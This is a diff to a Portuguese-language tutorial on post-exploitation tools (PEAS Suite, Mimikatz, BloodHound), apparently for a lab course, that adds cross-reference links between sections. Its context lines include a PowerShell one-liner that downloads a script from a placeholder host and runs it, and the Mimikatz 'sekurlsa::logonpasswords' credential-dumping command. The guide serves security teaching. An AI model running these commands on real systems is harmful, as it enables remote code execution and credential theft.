@@ -79,6 +79,8 @@ powershell -c "IEX(New-Object Net.WebClient).DownloadString('http://<seu_ip>:808
 
 **O que observar:** As seções do relatório e as cores: os itens em destaque são os primeiros a revisar e corrigir.
 
+**Veja também:** [Nessus](03-analise-vulnerabilidades.md#32-nessus) (alternativa: auditoria autenticada com relatórios) · [SearchSploit](05-exploracao-servicos-bancos-dados.md#52-searchsploit) (complemento: pesquisa *exploits* públicos por versão)
+
 ## 6.2 Mimikatz — v2.2.0 { #62-mimikatz }
 
 <span class="tool-tag">windows</span> <span class="tool-tag">senhas</span> <span class="tool-tag">active-directory</span> <span class="tool-tag">terminal</span>
@@ -147,6 +149,8 @@ sekurlsa::logonpasswords
 ```
 
 **O que observar:** As sessões abertas e os dados guardados de cada conta; com proteções ativas, como o *Credential Guard*, parte deles deixa de aparecer.
+
+**Veja também:** [PEAS Suite](#61-peas-suite-linpeas-winpeas) (alternativa: procura credenciais expostas em arquivos) · [Hashcat](08-criptoanalise-senhas.md#81-hashcat) (complemento: avalia a força dos *hashes*) · [BloodHound](#63-bloodhound) (complemento: mostra relações de risco no domínio)
 
 ## 6.3 BloodHound — v9.10.1 { #63-bloodhound }
 
@@ -249,3 +253,5 @@ bloodhound-ce-python -u aluno -p 'SenhaDeTeste' -d lab.example -ns 192.168.56.10
 ```
 
 **O que observar:** Os arquivos JSON gerados; ao importá-los na interface, o grafo mostra usuários, grupos e as relações entre eles.
+
+**Veja também:** [NetExec](05-exploracao-servicos-bancos-dados.md#54-netexec-nxc) (complemento: avalia credenciais e permissões na rede) · [Mimikatz](#62-mimikatz) (complemento: mostra o risco de credenciais na memória)
